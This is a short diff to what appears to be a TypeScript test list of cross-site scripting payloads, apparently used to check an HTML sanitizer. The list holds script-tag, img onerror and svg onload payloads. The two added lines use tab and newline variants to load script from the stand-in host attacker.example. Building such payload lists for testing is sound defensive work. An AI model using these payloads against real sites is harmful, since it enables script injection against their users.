@@ -58,6 +58,8 @@ export const SCRIPT_ATTACKS: readonly string[] = [
   '<script>alert(1)</script>',
   '<SCRIPT SRC=//attacker.example/x.js></SCRIPT>',
   '<script/src=data:,alert(1)>',
+  '<script\tsrc=//attacker.example/x.js></script>',
+  '<script\nsrc=//attacker.example/x.js></script>',
   '<img src=x onerror=alert(1)>',
   '<img/src/onerror=alert(1)>',
   '<svg onload=alert(1)>',
